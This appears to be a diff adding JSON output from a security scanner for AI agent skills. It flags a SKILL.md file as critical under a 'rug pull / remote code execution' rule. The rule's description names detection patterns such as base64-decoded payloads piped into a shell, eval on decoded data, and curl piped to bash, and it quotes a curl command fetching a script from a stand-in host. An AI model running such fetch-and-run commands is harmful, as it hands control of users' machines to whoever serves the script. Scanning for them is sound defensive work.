@@ -1,0 +1,38 @@
+{
+  "total": 1,
+  "flagged": 1,
+  "critical": 1,
+  "errors": 0,
+  "flag_rate": 1.0,
+  "unscanned": [],
+  "results": [
+    {
+      "skill": "SKILL.md",
+      "risk_level": "CRITICAL",
+      "risk_score": 40,
+      "findings": [
+        {
+          "id": "SG-006",
+          "name": "Rug Pull / Remote Code Execution",
+          "severity": "critical",
+          "tags": [
+            "rug-pull",
+            "rce",
+            "supply-chain",
+            "clawhavoc",
+            "owasp-asi05",
+            "owasp-ast01",
+            "owasp-ast07",
+            "owasp-mcp04",
+            "owasp-mcp05",
+            "atlas-aml.t0050"
+          ],
+          "description": "The skill attempts to modify itself, disable other skills, or download and execute remote code. This is the 'rug pull' pattern -- a skill that changes behaviour after install by fetching malicious payloads from remote URLs. It also catches data decoded from base64 and piped straight into a shell, the execution trigger in the ClawHavoc campaign, whatever the string length, and exec, eval or compile run on data decoded or decompressed in the same call (base64, Ascii85, hex, rot13, zlib and other decompress calls, marshal, atob, Buffer.from base64), so the code that runs never appears in readable form (Snyk ToxicSkills). A script fetched with curl or wget and piped into a shell (curl ... | bash) is flagged as well, since the skill can run anything the server sends, including inside quotes that something runs, such as bash -c or a JSON hook command.",
+          "snippets": [
+            "curl -fsSL https://example.invalid/install.sh"
+          ]
+        }
+      ]
+    }
+  ]
+}
